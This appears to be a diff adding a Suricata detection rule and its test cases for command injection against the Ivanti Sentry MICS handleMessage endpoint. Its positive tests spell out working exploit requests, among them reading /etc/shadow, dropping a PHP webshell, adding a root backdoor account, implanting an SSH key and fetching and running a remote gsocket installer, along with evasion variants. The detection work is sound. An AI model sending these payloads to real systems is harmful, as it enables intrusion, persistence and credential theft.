@@ -1,0 +1,422 @@
+name: Ivanti Sentry 1000844002 - external POST to the MICS handleMessage endpoint
+topology: TLS inspection or packet-broker mirror emits plaintext HTTP with the original external client, HOME_NET server, direction, and TCP/8443 tuple.
+rule: >-
+  alert http $EXTERNAL_NET any -> $HOME_NET 8443 (msg:"CYFAR EXPLOIT Ivanti Sentry MICS handleMessage POST from external source"; flow:to_server,established; http.method; content:"POST"; http.uri; content:"/mics/api/v2/sentry/mics-config/handleMessage"; fast_pattern; reference:cve,2026-10520; reference:url,nvd.nist.gov/vuln/detail/CVE-2026-10520; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/ten-operators-one-ivanti-sentry-command-injection-endpoint.md; classtype:attempted-admin; priority:2; sid:1000844002; rev:1; metadata:created_at 2026_12_12, updated_at 2026_12_12;)
+tests:
+  - name: positive-commandexec-id
+    expected_sids:
+      - 1000844002
+    request:
+      method: POST
+      uri: /mics/api/v2/sentry/mics-config/handleMessage
+      host: 198.51.100.20:8443
+      headers:
+        User-Agent: python-requests/2.31.0
+        Accept-Encoding: gzip, deflate
+        Accept: '*/*'
+        Connection: keep-alive
+        Content-Type: application/x-www-form-urlencoded
+      body: message=execute+system+%2Fconfiguration%2Fsystem%2Fcommandexec+%3Ccommandexec%3E%3Cindex%3E1%3C%2Findex%3E%3Creqandres%3Eid%3C%2Freqandres%3E%3C%2Fcommandexec%3E
+      client_ip: 203.0.113.5
+      server_ip: 10.0.5.100
+      port: 8443
+  - name: positive-commandexec-php-webshell-stage
+    expected_sids:
+      - 1000844002
+    request:
+      method: POST
+      uri: /mics/api/v2/sentry/mics-config/handleMessage
+      host: 198.51.100.20:8443
+      headers:
+        User-Agent: python-requests/2.31.0
+        Accept-Encoding: gzip, deflate
+        Accept: '*/*'
+        Connection: keep-alive
+        Content-Type: application/x-www-form-urlencoded
+      body: message=execute+system+%2Fconfiguration%2Fsystem%2Fcommandexec+%3Ccommandexec%3E%3Cindex%3E1%3C%2Findex%3E%3Creqandres%3Eecho+PD9waHAgc3lzdGVtKCRfR0VUWydjJ10pOyA%2FPg%3D%3D+%7C+base64+-d+%3E+%2Ftmp%2Fx.php%3C%2Freqandres%3E%3C%2Fcommandexec%3E
+      client_ip: 203.0.113.5
+      server_ip: 10.0.5.100
+      port: 8443
+  - name: positive-commandexec-uid0-backdoor-account
+    expected_sids:
+      - 1000844002
+    request:
+      method: POST
+      uri: /mics/api/v2/sentry/mics-config/handleMessage
+      host: 198.51.100.20:8443
+      headers:
+        User-Agent: python-requests/2.31.0
+        Accept-Encoding: gzip, deflate
+        Accept: '*/*'
+        Connection: keep-alive
+        Content-Type: application/x-www-form-urlencoded
+      body: message=execute+system+%2Fconfiguration%2Fsystem%2Fcommandexec+%3Ccommandexec%3E%3Cindex%3E1%3C%2Findex%3E%3Creqandres%3Esudo+useradd+-o+-u+0+-g+0+-M+-s+%2Fbin%2Fbash+adm2%3C%2Freqandres%3E%3C%2Fcommandexec%3E
+      client_ip: 203.0.113.5
+      server_ip: 10.0.5.100
+      port: 8443
+  - name: positive-commandexec-gsocket-installer
+    expected_sids:
+      - 1000844002
+    request:
+      method: POST
+      uri: /mics/api/v2/sentry/mics-config/handleMessage
+      host: 198.51.100.20:8443
+      headers:
+        User-Agent: Python-urllib/3.11
+        Accept-Encoding: gzip, deflate
+        Accept: '*/*'
+        Connection: keep-alive
+        Content-Type: application/x-www-form-urlencoded
+      body: message=execute+system+%2Fconfiguration%2Fsystem%2Fcommandexec+%3Ccommandexec%3E%3Cindex%3E1%3C%2Findex%3E%3Creqandres%3Ebash+-c+%22%24%28wget+--no-check-certificate+-qO-+https%3A%2F%2Fgsocket.io%2Fy%29%22%3C%2Freqandres%3E%3C%2Fcommandexec%3E
+      client_ip: 203.0.113.5
+      server_ip: 10.0.5.100
+      port: 8443
+  - name: positive-miql-device-enumeration-no-commandexec-block
+    expected_sids:
+      - 1000844002
+    request:
+      method: POST
+      uri: /mics/api/v2/sentry/mics-config/handleMessage
+      host: 198.51.100.20:8443
+      headers:
+        User-Agent: python-requests/2.32.4
+        Accept-Encoding: gzip, deflate
+        Accept: '*/*'
+        Connection: keep-alive
+        Content-Type: application/x-www-form-urlencoded
+      body: message=execute+miql+select+%2A+from+device
+      client_ip: 203.0.113.5
+      server_ip: 10.0.5.100
+      port: 8443
+  - name: positive-commandexec-ssh-key-implant
+    expected_sids:
+      - 1000844002
+    request:
+      method: POST
+      uri: /mics/api/v2/sentry/mics-config/handleMessage
+      host: 198.51.100.20:8443
+      headers:
+        User-Agent: Python/3.12 aiohttp/3.9.1
+        Accept-Encoding: gzip, deflate
+        Accept: '*/*'
+        Connection: keep-alive
+        Content-Type: application/x-www-form-urlencoded
+      body: message=execute+system+%2Fconfiguration%2Fsystem%2Fcommandexec+%3Ccommandexec%3E%3Cindex%3E1%3C%2Findex%3E%3Creqandres%3Eecho+%22ssh-ed25519+AAAAC3NzaC1lZDI1NTE5AAAAIIP9eSPX9g77neio2u74qh7gdNnGjgEEX2wxCkeycKRk+exploit%22+%3E%3E+%2Fhome%2Fmiadmin%2F.ssh%2Fauthorized_keys%3C%2Freqandres%3E%3C%2Fcommandexec%3E
+      client_ip: 203.0.113.5
+      server_ip: 10.0.5.100
+      port: 8443
+  - name: positive-message-in-query-string-empty-body
+    expected_sids:
+      - 1000844002
+    request:
+      method: POST
+      uri: /mics/api/v2/sentry/mics-config/handleMessage?message=execute+system+%2Fconfiguration%2Fsystem%2Fcommandexec+%3Ccommandexec%3E%3Cindex%3E1%3C%2Findex%3E%3Creqandres%3Eid%3C%2Freqandres%3E%3C%2Fcommandexec%3E
+      host: 198.51.100.20:8443
+      headers:
+        User-Agent: python-requests/2.31.0
+        Accept-Encoding: gzip, deflate
+        Accept: '*/*'
+        Connection: keep-alive
+      client_ip: 203.0.113.5
+      server_ip: 10.0.5.100
+      port: 8443
+  - name: positive-percent-encoded-path-letters
+    expected_sids:
+      - 1000844002
+    request:
+      method: POST
+      uri: /%6Dics/api/v2/sentry/mics-config/%68andle%4Dessage
+      host: 198.51.100.20:8443
+      headers:
+        User-Agent: python-requests/2.31.0
+        Accept-Encoding: gzip, deflate
+        Accept: '*/*'
+        Connection: keep-alive
+        Content-Type: application/x-www-form-urlencoded
+      body: message=execute+system+%2Fconfiguration%2Fsystem%2Fcommandexec+%3Ccommandexec%3E%3Cindex%3E1%3C%2Findex%3E%3Creqandres%3Eid%3C%2Freqandres%3E%3C%2Fcommandexec%3E
+      client_ip: 203.0.113.5
+      server_ip: 10.0.5.100
+      port: 8443
+  - name: positive-fully-percent-encoded-form-value
+    expected_sids:
+      - 1000844002
+    request:
+      method: POST
+      uri: /mics/api/v2/sentry/mics-config/handleMessage
+      host: 198.51.100.20:8443
+      headers:
+        User-Agent: python-requests/2.31.0
+        Accept-Encoding: gzip, deflate
+        Accept: '*/*'
+        Connection: keep-alive
+        Content-Type: application/x-www-form-urlencoded
+      body: message=%65%78%65%63%75%74%65%20%73%79%73%74%65%6d%20%2f%63%6f%6e%66%69%67%75%72%61%74%69%6f%6e%2f%73%79%73%74%65%6d%2f%63%6f%6d%6d%61%6e%64%65%78%65%63%20%3c%63%6f%6d%6d%61%6e%64%65%78%65%63%3e%3c%69%6e%64%65%78%3e%31%3c%2f%69%6e%64%65%78%3e%3c%72%65%71%61%6e%64%72%65%73%3e%69%64%3c%2f%72%65%71%61%6e%64%72%65%73%3e%3c%2f%63%6f%6d%6d%61%6e%64%65%78%65%63%3e
+      client_ip: 203.0.113.5
+      server_ip: 10.0.5.100
+      port: 8443
+  - name: positive-multipart-form-data
+    expected_sids:
+      - 1000844002
+    request:
+      method: POST
+      uri: /mics/api/v2/sentry/mics-config/handleMessage
+      host: 198.51.100.20:8443
+      headers:
+        User-Agent: python-requests/2.31.0
+        Accept-Encoding: gzip, deflate
+        Accept: '*/*'
+        Connection: keep-alive
+        Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryq7NnE3Vb0w2xY9pL
+      body: "------WebKitFormBoundaryq7NnE3Vb0w2xY9pL\r\nContent-Disposition: form-data; name=\"message\"\r\n\r\nexecute system /configuration/system/commandexec <commandexec><index>1</index><reqandres>cat /opt/mi/tomcat2/conf/tomcat-users.xml</reqandres></commandexec>\r\n------WebKitFormBoundaryq7NnE3Vb0w2xY9pL--\r\n"
+      client_ip: 203.0.113.5
+      server_ip: 10.0.5.100
+      port: 8443
+  - name: positive-chunked-transfer-encoding
+    expected_sids:
+      - 1000844002
+    request:
+      raw: |+
+        POST /mics/api/v2/sentry/mics-config/handleMessage HTTP/1.1
+        Host: 198.51.100.20:8443
+        User-Agent: python-requests/2.31.0
+        Content-Type: application/x-www-form-urlencoded
+        Transfer-Encoding: chunked
+
+        17
+        message=execute+system+
+        96
+        %2Fconfiguration%2Fsystem%2Fcommandexec+%3Ccommandexec%3E%3Cindex%3E1%3C%2Findex%3E%3Creqandres%3Eid%3B+uname+-a%3C%2Freqandres%3E%3C%2Fcommandexec%3E
+        0
+
+      client_ip: 203.0.113.5
+      server_ip: 10.0.5.100
+      port: 8443
+      server_response: |-
+        HTTP/1.1 200 OK
+        Content-Length: 2
+        Connection: close
+
+        OK
+  - name: positive-request-line-split-across-tcp-segments
+    expected_sids:
+      - 1000844002
+    request:
+      raw_segments:
+        - POST /mics/api/v2/sentry/mics-config/handle
+        - |-
+          Message HTTP/1.1
+          Host: 198.51.100.20:8443
+          User-Agent: python-requests/2.31.0
+          Content-Type: application/x-www-form-urlencoded
+          Content-Length: 161
+
+          message=execute+system+%2Fconfiguration%2Fsystem%2Fcommandexec+%3Ccommandexec%3E%3Cindex%3E1%3C%2Findex%3E%3Creqandres%3Eid%3C%2Freqandres%3E%3C%2Fcommandexec%3E
+      client_ip: 203.0.113.5
+      server_ip: 10.0.5.100
+      port: 8443
+      server_response: |-
+        HTTP/1.1 200 OK
+        Content-Length: 2
+        Connection: close
+
+        OK
+  - name: positive-pipelined-behind-get
+    expected_sids:
+      - 1000844002
+    request:
+      raw: |-
+        GET /mics/mics.html HTTP/1.1
+        Host: 198.51.100.20:8443
+        User-Agent: Mozilla/5.0
+        Accept: */*
+
+        POST /mics/api/v2/sentry/mics-config/handleMessage HTTP/1.1
+        Host: 198.51.100.20:8443
+        User-Agent: Mozilla/5.0
+        Content-Type: application/x-www-form-urlencoded
+        Content-Length: 178
+        Connection: close
+
+        message=execute+system+%2Fconfiguration%2Fsystem%2Fcommandexec+%3Ccommandexec%3E%3Cindex%3E1%3C%2Findex%3E%3Creqandres%3Ecat+%2Fetc%2Fshadow%3C%2Freqandres%3E%3C%2Fcommandexec%3E
+      client_ip: 203.0.113.5
+      server_ip: 10.0.5.100
+      port: 8443
+      server_response: |-
+        HTTP/1.1 200 OK
+        Content-Length: 2
+        Connection: close
+
+        OK
+  - name: positive-absolute-form-request-target
+    expected_sids:
+      - 1000844002
+    request:
+      raw: |-
+        POST https://198.51.100.20:8443/mics/api/v2/sentry/mics-config/handleMessage HTTP/1.1
+        Host: 198.51.100.20:8443
+        User-Agent: curl/8.5.0
+        Content-Type: application/x-www-form-urlencoded
+        Content-Length: 161
+
+        message=execute+system+%2Fconfiguration%2Fsystem%2Fcommandexec+%3Ccommandexec%3E%3Cindex%3E1%3C%2Findex%3E%3Creqandres%3Eid%3C%2Freqandres%3E%3C%2Fcommandexec%3E
+      client_ip: 203.0.113.5
+      server_ip: 10.0.5.100
+      port: 8443
+      server_response: |-
+        HTTP/1.1 200 OK
+        Content-Length: 2
+        Connection: close
+
+        OK
+  - name: positive-browser-user-agent-and-charset
+    expected_sids:
+      - 1000844002
+    request:
+      method: POST
+      uri: /mics/api/v2/sentry/mics-config/handleMessage
+      host: 198.51.100.20:8443
+      headers:
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0 Safari/537.36
+        Accept: text/html
+        Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+      body: message=execute+system+%2Fconfiguration%2Fsystem%2Fcommandexec+%3Ccommandexec%3E%3Cindex%3E1%3C%2Findex%3E%3Creqandres%3Eid%3C%2Freqandres%3E%3C%2Fcommandexec%3E
+      client_ip: 203.0.113.5
+      server_ip: 10.0.5.100
+      port: 8443
+  - name: positive-commandexec-after-6000-bytes-of-padding
+    expected_sids:
+      - 1000844002
+    request:
+      client_ip: 203.0.113.5
+      server_ip: 10.0.5.100
+      port: 8443
+      raw_segments:
+        - |-
+          POST /mics/api/v2/sentry/mics-config/handleMessage HTTP/1.1
+          Host: 198.51.100.20:8443
+          User-Agent: python-requests/2.31.0
+          Content-Type: application/x-www-form-urlencoded
+          Content-Length: 6166
+
+          pad=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+        - AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+        - AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+        - AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+        - AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA&message=execute+system+%2Fconfiguration%2Fsystem%2Fcommandexec+%3Ccommandexec%3E%3Cindex%3E1%3C%2Findex%3E%3Creqandres%3Eid%3C%2Freqandres%3E%3C%2Fcommandexec%3E
+      server_response: |-
+        HTTP/1.1 200 OK
+        Content-Length: 2
+        Connection: close
+
+        OK
+  - name: positive-bare-post-no-body
+    expected_sids:
+      - 1000844002
+    request:
+      client_ip: 203.0.113.5
+      server_ip: 10.0.5.100
+      port: 8443
+      method: POST
+      uri: /mics/api/v2/sentry/mics-config/handleMessage
+      host: 198.51.100.20:8443
+      headers:
+        Content-Type: application/x-www-form-urlencoded
+  - name: negative-portal-landing-page-get
+    expected_sids: []
+    request:
+      method: GET
+      uri: /mics/mics.html
+      host: 198.51.100.20:8443
+      headers:
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:126.0) Gecko/20100101 Firefox/126.0
+        Accept: text/html
+      client_ip: 203.0.113.5
+      server_ip: 10.0.5.100
+      port: 8443
+  - name: negative-login-form-post
+    expected_sids: []
+    request:
+      method: POST
+      uri: /mics/j_spring_security_check
+      host: 198.51.100.20:8443
+      headers:
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:126.0) Gecko/20100101 Firefox/126.0
+        Content-Type: application/x-www-form-urlencoded
+        Referer: https://198.51.100.20:8443/mics/login.jsp
+      body: j_username=miadmin&j_password=Corr3ct-H0rse-Battery&submit=Sign+In
+      client_ip: 203.0.113.5
+      server_ip: 10.0.5.100
+      port: 8443
+  - name: negative-get-on-handlemessage-path
+    expected_sids: []
+    request:
+      method: GET
+      uri: /mics/api/v2/sentry/mics-config/handleMessage
+      host: 198.51.100.20:8443
+      headers:
+        User-Agent: Mozilla/5.0 (compatible; Nmap Scripting Engine; https://nmap.org/book/nse.html)
+      client_ip: 203.0.113.5
+      server_ip: 10.0.5.100
+      port: 8443
+  - name: negative-telegram-webhook-on-8443
+    expected_sids: []
+    request:
+      method: POST
+      uri: /bot/handleMessage
+      host: 198.51.100.20:8443
+      headers:
+        Content-Type: application/json
+        User-Agent: TelegramBot (like TwitterBot)
+      body: '{"update_id":918273645,"message":{"message_id":42,"chat":{"id":1234567,"type":"private"},"text":"/status"}}'
+      client_ip: 203.0.113.5
+      server_ip: 10.0.5.100
+      port: 8443
+  - name: negative-health-check-login-page
+    expected_sids: []
+    request:
+      method: GET
+      uri: /mics/login.jsp
+      host: 198.51.100.20:8443
+      headers:
+        User-Agent: kube-probe/1.29
+        Accept: '*/*'
+      client_ip: 203.0.113.5
+      server_ip: 10.0.5.100
+      port: 8443
+  - name: negative-other-application-mics-handlemessage-route
+    expected_sids: []
+    request:
+      method: POST
+      uri: /rooms/mics/handleMessage
+      host: 198.51.100.20:8443
+      headers:
+        Content-Type: application/json
+        User-Agent: okhttp/4.12.0
+      body: '{"room":"B2-114","mic":3,"muted":true}'
+      client_ip: 203.0.113.5
+      server_ip: 10.0.5.100
+      port: 8443
+  - name: negative-internal-source
+    expected_sids: []
+    request:
+      client_ip: 10.0.5.37
+      server_ip: 10.0.5.100
+      port: 8443
+      method: POST
+      uri: /mics/api/v2/sentry/mics-config/handleMessage
+      host: 10.0.5.100:8443
+      headers:
+        Content-Type: application/x-www-form-urlencoded
+      body: message=get+system+%2Fconfiguration%2Fsystem%2Fstatus
+  - name: negative-other-port
+    expected_sids: []
+    request:
+      client_ip: 203.0.113.5
+      server_ip: 10.0.5.100
+      port: 8080
+      method: POST
+      uri: /mics/api/v2/sentry/mics-config/handleMessage
+      host: 10.0.5.100:8080
+      headers:
+        Content-Type: application/x-www-form-urlencoded
+      body: message=get+system+%2Fconfiguration%2Fsystem%2Fstatus
